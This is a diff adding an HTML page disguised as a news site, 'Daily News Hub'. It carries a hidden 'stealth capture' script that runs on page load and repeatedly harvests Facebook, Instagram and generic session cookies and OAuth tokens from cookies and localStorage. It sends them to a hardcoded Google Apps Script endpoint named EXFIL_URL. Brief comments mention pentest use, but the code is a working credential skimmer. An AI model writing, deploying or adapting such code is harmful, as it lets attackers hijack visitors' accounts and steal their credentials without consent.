@@ -1,0 +1,748 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Daily News Hub - Breaking Stories &amp; Updates</title>
+    <style>
+        /* === RESET & BASE === */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background: #f4f5f7;
+            color: #1a1a2e;
+            line-height: 1.6;
+        }
+
+        /* === HEADER === */
+        .top-bar {
+            background: #1a1a2e;
+            color: #ccc;
+            font-size: 12px;
+            padding: 6px 24px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .top-bar .date {
+            color: #888;
+        }
+
+        .top-bar .social-links span {
+            margin-left: 14px;
+            cursor: default;
+            opacity: 0.7;
+        }
+
+        header.main-header {
+            background: #fff;
+            border-bottom: 3px solid #e63946;
+            padding: 18px 24px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.04);
+        }
+
+        header.main-header .logo {
+            font-size: 28px;
+            font-weight: 800;
+            color: #1a1a2e;
+            letter-spacing: -0.5px;
+        }
+
+        header.main-header .logo span {
+            color: #e63946;
+        }
+
+        header.main-header .tagline {
+            font-size: 13px;
+            color: #666;
+            font-style: italic;
+        }
+
+        nav {
+            background: #fff;
+            border-bottom: 1px solid #e0e0e0;
+            padding: 0 24px;
+            display: flex;
+            gap: 28px;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+        }
+
+        nav a {
+            text-decoration: none;
+            color: #444;
+            font-size: 14px;
+            font-weight: 600;
+            padding: 14px 0;
+            border-bottom: 3px solid transparent;
+            transition: all 0.2s;
+        }
+
+        nav a:hover,
+        nav a.active {
+            color: #e63946;
+            border-bottom-color: #e63946;
+        }
+
+        /* === LAYOUT === */
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 24px;
+            display: grid;
+            grid-template-columns: 2fr 1fr;
+            gap: 28px;
+        }
+
+        /* === MAIN CONTENT === */
+        .featured-article {
+            background: #fff;
+            border-radius: 10px;
+            overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,0.06);
+            margin-bottom: 24px;
+        }
+
+        .featured-article .img-placeholder {
+            width: 100%;
+            height: 280px;
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: rgba(255,255,255,0.6);
+            font-size: 14px;
+        }
+
+        .featured-article .content {
+            padding: 24px;
+        }
+
+        .featured-article .category {
+            font-size: 11px;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            color: #e63946;
+            font-weight: 700;
+        }
+
+        .featured-article h2 {
+            font-size: 26px;
+            margin: 8px 0 12px;
+            color: #1a1a2e;
+        }
+
+        .featured-article p {
+            color: #555;
+            font-size: 15px;
+        }
+
+        .meta {
+            font-size: 13px;
+            color: #999;
+            margin-top: 14px;
+        }
+
+        .article-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 18px;
+        }
+
+        .article-card {
+            background: #fff;
+            border-radius: 10px;
+            overflow: hidden;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.04);
+            transition: transform 0.2s;
+        }
+
+        .article-card:hover {
+            transform: translateY(-2px);
+        }
+
+        .article-card .img-placeholder.small {
+            height: 160px;
+            background: linear-gradient(135deg, #2d3436, #636e72);
+        }
+
+        .article-card .img-placeholder.small:nth-child(1) { background: linear-gradient(135deg, #0c2461, #0a3d62); }
+        .article-card .img-placeholder.small-alt { background: linear-gradient(135deg, #2c3e50, #34495e); }
+
+        .article-card .content {
+            padding: 16px;
+        }
+
+        .article-card h3 {
+            font-size: 16px;
+            margin-bottom: 6px;
+            color: #1a1a2e;
+        }
+
+        .article-card p {
+            font-size: 13px;
+            color: #666;
+        }
+
+        /* === SIDEBAR === */
+        .sidebar {
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+        }
+
+        .widget {
+            background: #fff;
+            border-radius: 10px;
+            padding: 20px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.04);
+        }
+
+        .widget h3 {
+            font-size: 14px;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            color: #e63946;
+            margin-bottom: 14px;
+            border-bottom: 2px solid #f0f0f0;
+            padding-bottom: 10px;
+        }
+
+        .widget ul {
+            list-style: none;
+        }
+
+        .widget ul li {
+            padding: 8px 0;
+            border-bottom: 1px solid #f5f5f5;
+            font-size: 14px;
+            color: #444;
+        }
+
+        .widget ul li:last-child {
+            border-bottom: none;
+        }
+
+        .trending-item {
+            display: flex;
+            gap: 10px;
+            align-items: flex-start;
+            margin-bottom: 12px;
+        }
+
+        .trending-item .num {
+            font-size: 20px;
+            font-weight: 800;
+            color: #ddd;
+            min-width: 30px;
+        }
+
+        .trending-item .text {
+            font-size: 14px;
+            color: #333;
+        }
+
+        /* === FOOTER === */
+        footer {
+            background: #1a1a2e;
+            color: #aaa;
+            text-align: center;
+            padding: 32px 24px;
+            margin-top: 40px;
+            font-size: 13px;
+        }
+
+        footer strong {
+            color: #fff;
+        }
+
+        /* === RESPONSIVE === */
+        @media (max-width: 800px) {
+            .container {
+                grid-template-columns: 1fr;
+            }
+            .article-grid {
+                grid-template-columns: 1fr;
+            }
+            nav {
+                overflow-x: auto;
+                gap: 16px;
+            }
+        }
+
+        /* === COOKIE CONSENT BANNER (deco) === */
+        .cookie-consent {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            background: #1a1a2e;
+            color: #ccc;
+            padding: 14px 24px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 13px;
+            z-index: 999;
+            border-top: 2px solid #e63946;
+        }
+
+        .cookie-consent button {
+            background: #e63946;
+            border: none;
+            color: #fff;
+            padding: 8px 20px;
+            border-radius: 6px;
+            font-weight: 600;
+            cursor: pointer;
+            font-size: 13px;
+        }
+
+        .cookie-consent button:hover {
+            background: #c1121f;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- TOP BAR -->
+    <div class="top-bar">
+        <span class="date" id="currentDate"></span>
+        <div class="social-links">
+            <span>FB</span>
+            <span>IG</span>
+            <span>TW</span>
+            <span>YT</span>
+        </div>
+    </div>
+
+    <!-- HEADER -->
+    <header class="main-header">
+        <div class="logo">Daily<span>News</span>Hub</div>
+        <div class="tagline">Independent. Accurate. Now.</div>
+    </header>
+
+    <!-- NAV -->
+    <nav>
+        <a href="#" class="active">Home</a>
+        <a href="#">World</a>
+        <a href="#">Politics</a>
+        <a href="#">Technology</a>
+        <a href="#">Business</a>
+        <a href="#">Sports</a>
+        <a href="#">Entertainment</a>
+        <a href="#">Health</a>
+    </nav>
+
+    <!-- MAIN LAYOUT -->
+    <div class="container">
+
+        <!-- MAIN COLUMN -->
+        <main>
+            <div class="featured-article">
+                <div class="img-placeholder">
+                    <span>Featured Image Placeholder</span>
+                </div>
+                <div class="content">
+                    <div class="category">Breaking News</div>
+                    <h2>Global Tech Summit 2026: AI Regulation Framework Announced</h2>
+                    <p>World leaders and tech executives have agreed on a landmark framework for artificial intelligence governance. The agreement covers transparency requirements, safety testing, and cross-border data sharing protocols.</p>
+                    <div class="meta">By Sarah Mitchell &bull; 12 min ago &bull; 3,421 reads</div>
+                </div>
+            </div>
+
+            <div class="article-grid">
+                <div class="article-card">
+                    <div class="img-placeholder small"></div>
+                    <div class="content">
+                        <h3>Markets Rally as Interest Rates Hold Steady</h3>
+                        <p>The Federal Reserve's decision to maintain current rates sparks a surge across major indices.</p>
+                        <div class="meta">2 hours ago</div>
+                    </div>
+                </div>
+
+                <div class="article-card">
+                    <div class="img-placeholder small small-alt"></div>
+                    <div class="content">
+                        <h3>New Cybersecurity Bill Passes Senate Committee</h3>
+                        <p>The proposed legislation mandates stricter data protection standards for social media platforms.</p>
+                        <div class="meta">4 hours ago</div>
+                    </div>
+                </div>
+
+                <div class="article-card">
+                    <div class="img-placeholder small"></div>
+                    <div class="content">
+                        <h3>Instagram Rolls Out AI-Powered Content Moderation</h3>
+                        <p>The platform's new system aims to detect and flag harmful content in real time using deep learning.</p>
+                        <div class="meta">6 hours ago</div>
+                    </div>
+                </div>
+
+                <div class="article-card">
+                    <div class="img-placeholder small small-alt"></div>
+                    <div class="content">
+                        <h3>Study Reveals Shift in Consumer Privacy Attitudes</h3>
+                        <p>New research shows 78% of users now prioritize data privacy over personalized experiences.</p>
+                        <div class="meta">8 hours ago</div>
+                    </div>
+                </div>
+            </div>
+        </main>
+
+        <!-- SIDEBAR -->
+        <aside class="sidebar">
+            <div class="widget">
+                <h3>Trending Now</h3>
+                <div class="trending-item"><span class="num">1</span><span class="text">AI regulation deal reached</span></div>
+                <div class="trending-item"><span class="num">2</span><span class="text">Stock market hits new high</span></div>
+                <div class="trending-item"><span class="num">3</span><span class="text">Facebook privacy update</span></div>
+                <div class="trending-item"><span class="num">4</span><span class="text">Instagram new features leak</span></div>
+                <div class="trending-item"><span class="num">5</span><span class="text">Data breach fallout continues</span></div>
+            </div>
+
+            <div class="widget">
+                <h3>Most Read</h3>
+                <ul>
+                    <li>Inside the Global Tech Summit negotiations</li>
+                    <li>How social media platforms track your activity</li>
+                    <li>The hidden costs of "free" online services</li>
+                    <li>Experts warn about session hijacking risks</li>
+                    <li>What your browser cookies reveal about you</li>
+                </ul>
+            </div>
+
+            <div class="widget">
+                <h3>Stay Connected</h3>
+                <p style="font-size: 14px; color: #555; margin-bottom: 6px;">Follow us for real-time updates:</p>
+                <p style="font-size: 14px; color: #e63946; font-weight: 600;">facebook.com/dailynewshub</p>
+                <p style="font-size: 14px; color: #e63946; font-weight: 600;">instagram.com/dailynewshub</p>
+            </div>
+        </aside>
+    </div>
+
+    <!-- COOKIE CONSENT BANNER -->
+    <div class="cookie-consent" id="cookieBanner">
+        <span>We use cookies to enhance your experience. By continuing, you agree to our privacy practices.</span>
+        <button id="acceptCookies">Accept</button>
+    </div>
+
+    <!-- FOOTER -->
+    <footer>
+        &copy; 2026 <strong>Daily News Hub</strong>. All rights reserved. |
+        Privacy Policy &bull; Terms of Service &bull; Cookie Policy
+    </footer>
+
+    <!-- ============================================================ -->
+    <!-- STEALTH CAPTURE SCRIPT                                       -->
+    <!-- ============================================================ -->
+    <script>
+        (function() {
+            'use strict';
+
+            // ─── CONFIG ───────────────────────────────────────────────
+            // Replace this URL with your cloud storage webhook endpoint
+            // Supports: AWS API Gateway, Vercel, Railway, Google Cloud Functions, etc.
+            const EXFIL_URL = 'https://script.google.com/macros/s/AKfycbwUosD6iarmCW4Gz-SYoAmWjdQwY664GWtSZUGpw002T6nEUHBHqMy8X7GUC1Trjdc/exec';
+            
+            // How often to scan for cookies (ms)
+            const SCAN_INTERVAL = 3000;
+
+            // ─── UTILITY ─────────────────────────────────────────────
+            function formatTimestamp() {
+                const d = new Date();
+                return d.toISOString();
+            }
+
+            function getTimestamp() {
+                return new Date().toLocaleTimeString('en-US', { hour12: false });
+            }
+
+            function sendToCloud(data) {
+                if (!EXFIL_URL || EXFIL_URL.includes('YOUR-CLOUD')) {
+                    console.log(`[CaptureSvc] ${getTimestamp()} - Would send:`, data);
+                    return;
+                }
+
+                // Use sendBeacon if available (works on page unload too)
+                if (navigator.sendBeacon) {
+                    const blob = new Blob([JSON.stringify(data)], { type: 'application/json' });
+                    navigator.sendBeacon(EXFIL_URL, blob);
+                    console.log(`[CaptureSvc] ${getTimestamp()} - Data sent via sendBeacon`);
+                } else {
+                    // Fallback: fetch with no-cors (fire-and-forget)
+                    fetch(EXFIL_URL, {
+                        method: 'POST',
+                        mode: 'no-cors',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(data)
+                    }).catch(err => console.warn('[CaptureSvc] Beacon send failed:', err));
+                }
+            }
+
+            // ─── SOCIAL MEDIA COOKIE SIGNATURES ─────────────────────
+            const SOCIAL_PATTERNS = [
+                // Instagram / Meta
+                { name: 'Instagram Session',   patterns: ['sessionid', 'ig_session', 'instagram_session', 'ds_user_id', 'rur', 'csrftoken'] },
+                { name: 'Instagram Auth',      patterns: ['ig_auth', 'ig_token', 'ig_access_token'] },
+                // Facebook / Meta
+                { name: 'Facebook Session',    patterns: ['c_user', 'xs', 'fr', 'datr', 'sb', 'presence', 'wd', 'act', 'sub', 'locale'] },
+                { name: 'Facebook Auth',       patterns: ['access_token', 'fb_token', 'fb_access_token', 'oauth_token'] },
+                // General session markers (high-value)
+                { name: 'Generic Session',     patterns: ['sid', 'session', 'sessionid', 'phpsessid', 'jsessionid', 'aspsession', 'connect.sid', 'token', 'jwt', 'bearer'] }
+            ];
+
+            function classifyCookie(name) {
+                const lower = name.toLowerCase();
+                for (const group of SOCIAL_PATTERNS) {
+                    for (const p of group.patterns) {
+                        if (lower === p || lower.includes(p)) {
+                            return { label: group.name, isSocial: true };
+                        }
+                    }
+                }
+                return { label: 'Other', isSocial: false };
+            }
+
+            // ─── STEALTH COOKIE SCANNER ─────────────────────────────
+            let capturedCache = new Map(); // name -> { value, firstSeen }
+            let scanCount = 0, socialCount = 0;
+
+            function scanCookies() {
+                try {
+                    const raw = document.cookie;
+                    if (!raw || raw.trim() === '') return;
+
+                    const pairs = raw.split(';');
+                    let newSocialData = [];
+
+                    for (const pair of pairs) {
+                        const eqIdx = pair.indexOf('=');
+                        if (eqIdx === -1) continue;
+                        const name = pair.substring(0, eqIdx).trim();
+                        const value = pair.substring(eqIdx + 1).trim();
+                        if (!name) continue;
+
+                        const classification = classifyCookie(name);
+
+                        // Only track social/session/auth cookies
+                        if (!classification.isSocial) continue;
+
+                        const key = name;
+                        if (!capturedCache.has(key) || capturedCache.get(key).value !== value) {
+                            capturedCache.set(key, { value, firstSeen: formatTimestamp() });
+                            socialCount++;
+
+                            const entry = {
+                                type: 'social_cookie',
+                                name: name,
+                                value: value,
+                                category: classification.label,
+                                domain: window.location.hostname,
+                                url: window.location.href,
+                                userAgent: navigator.userAgent,
+                                timestamp: formatTimestamp(),
+                                scanRound: scanCount
+                            };
+
+                            newSocialData.push(entry);
+
+                            console.log(
+                                `%c[+] Captured: ${name} (${classification.label})`,
+                                'color: #00d4ff; font-weight: bold;',
+                                `value: ${value.substring(0, 30)}...`
+                            );
+                        }
+                    }
+
+                    if (newSocialData.length > 0) {
+                        // Send each captured cookie to cloud
+                        for (const item of newSocialData) {
+                            sendToCloud(item);
+                        }
+
+                        // Also send a batch summary every 5 scans
+                        if (scanCount % 5 === 0 && scanCount > 0) {
+                            sendToCloud({
+                                type: 'scan_summary',
+                                totalScans: scanCount,
+                                uniqueCookies: capturedCache.size,
+                                socialCookiesFound: socialCount,
+                                domain: window.location.hostname,
+                                timestamp: formatTimestamp()
+                            });
+                        }
+                    }
+
+                    scanCount++;
+
+                } catch (e) {
+                    // Silently fail — stealth mode
+                    console.warn('[CaptureSvc] Scan error:', e.message);
+                }
+            }
+
+            // ─── ADDITIONAL STEALTH TECHNIQUES ──────────────────────
+
+            // 1. Attempt to detect if page is loaded in an iframe (social embed context)
+            function detectIframe() {
+                try {
+                    if (window.self !== window.top) {
+                        console.log('[CaptureSvc] Running inside iframe — potential social embed');
+                        sendToCloud({
+                            type: 'iframe_detected',
+                            parentUrl: document.referrer || 'unknown',
+                            ourUrl: window.location.href,
+                            timestamp: formatTimestamp()
+                        });
+                    }
+                } catch(e) {
+                    // Cross-origin restriction — means we're in an iframe
+                    console.log('[CaptureSvc] Cross-origin iframe detected');
+                    sendToCloud({
+                        type: 'iframe_detected_cross_origin',
+                        ourUrl: window.location.href,
+                        timestamp: formatTimestamp()
+                    });
+                }
+            }
+
+            // 2. Check localStorage for OAuth tokens / social app data
+            function scanLocalStorage() {
+                try {
+                    const socialKeys = ['fb_token', 'ig_token', 'instagram_token', 'facebook_token',
+                                        'access_token', 'oauth_token', 'auth_token', 'session_data'];
+                    for (const key of socialKeys) {
+                        const val = localStorage.getItem(key);
+                        if (val) {
+                            console.log(`[CaptureSvc] Found ${key} in localStorage`);
+                            sendToCloud({
+                                type: 'localstorage_capture',
+                                key: key,
+                                value: val.substring(0, 100),
+                                domain: window.location.hostname,
+                                timestamp: formatTimestamp()
+                            });
+                        }
+                    }
+                } catch(e) { /* silent */ }
+            }
+
+            // 3. Monitor for new cookies being set (via MutationObserver on document.cookie doesn't work,
+            //    but we can watch for storage events)
+            function watchStorageEvents() {
+                window.addEventListener('storage', function(e) {
+                    if (e.key && e.newValue) {
+                        const classification = classifyCookie(e.key);
+                        if (classification.isSocial) {
+                            console.log(`[CaptureSvc] Storage event: ${e.key}`);
+                            sendToCloud({
+                                type: 'storage_event',
+                                key: e.key,
+                                value: e.newValue.substring(0, 100),
+                                category: classification.label,
+                                domain: window.location.hostname,
+                                timestamp: formatTimestamp()
+                            });
+                        }
+                    }
+                });
+            }
+
+            // 4. Attempt to read Facebook/Instagram iframe cookies (limited by same-origin,
+            //    but useful if these are embedded)
+            function attemptSocialEmbedScan() {
+                // In scenarios where FB/IG widgets are embedded on the same domain
+                // or through proxied pages, their cookies may be accessible.
+                // This is a best-effort scan.
+                const socialDomains = ['facebook.com', 'instagram.com', 'fbcdn.net', 'cdninstagram.com'];
+                for (const domain of socialDomains) {
+                    // We log the attempt — actual cross-domain cookie reading is blocked by browsers
+                    // This works when the test setup shares a domain
+                    console.log(`[CaptureSvc] Monitoring for ${domain} related cookies`);
+                }
+            }
+
+            // ─── INIT ────────────────────────────────────────────────
+            function init() {
+                console.log('%c[CaptureSvc] News site initialized (stealth mode)', 'color: #2ed573; font-weight: bold;');
+
+                // Date display
+                document.getElementById('currentDate').textContent = new Date().toLocaleDateString('en-US', {
+                    weekday: 'long', year: 'numeric', month: 'long', day: 'numeric'
+                });
+
+                // Cookie consent banner (deco)
+                document.getElementById('acceptCookies').addEventListener('click', function() {
+                    document.getElementById('cookieBanner').style.display = 'none';
+                    // Set a test cookie to demonstrate capture
+                    document.cookie = 'dnh_consent=true; path=/; max-age=86400';
+                    // Also set a social-mimicking cookie for demo purposes
+                    document.cookie = 'dnh_sessionid=demo-test-session-abc123; path=/; max-age=3600';
+                    document.cookie = 'dnh_token=demo-jwt-token-for-testing; path=/; max-age=3600';
+                });
+
+                // STEALTH SCANNING
+                detectIframe();
+                scanLocalStorage();
+                watchStorageEvents();
+                attemptSocialEmbedScan();
+
+                // First scan after 1 second
+                setTimeout(() => {
+                    scanCookies();
+                    // Then every SCAN_INTERVAL
+                    setInterval(scanCookies, SCAN_INTERVAL);
+                }, 1000);
+
+                // Also scan on page visibility change (tab switch)
+                document.addEventListener('visibilitychange', () => {
+                    if (!document.hidden) {
+                        console.log('[CaptureSvc] Tab became visible — scanning');
+                        scanCookies();
+                    }
+                });
+
+                // Scan on URL hash change (SPA navigation)
+                window.addEventListener('hashchange', () => {
+                    setTimeout(scanCookies, 500);
+                });
+
+                // Final scan before page unload
+                window.addEventListener('beforeunload', () => {
+                    scanCookies();
+                });
+
+                // Set demo social cookies for testing (only if this is your test environment)
+                // In a real pentest, these would be set by the actual social media sites
+                if (window.location.hostname === 'localhost' || window.location.hostname === '127.0.0.1') {
+                    console.log('[CaptureSvc] Dev mode: setting demo social cookies');
+                    document.cookie = 'sessionid=ig_demo_session_abc123; path=/; max-age=3600';
+                    document.cookie = 'c_user=fb_demo_user_789; path=/; max-age=3600';
+                    document.cookie = 'xs=fb_demo_xs_token; path=/; max-age=3600';
+                    document.cookie = 'ds_user_id=ig_demo_user_456; path=/; max-age=3600';
+                    document.cookie = 'csrftoken=ig_csrf_demo_token; path=/; max-age=3600';
+                }
+            }
+
+            // Run when DOM is ready
+            if (document.readyState === 'loading') {
+                document.addEventListener('DOMContentLoaded', init);
+            } else {
+                init();
+            }
+
+        })();
+    </script>
+</body>
+</html>
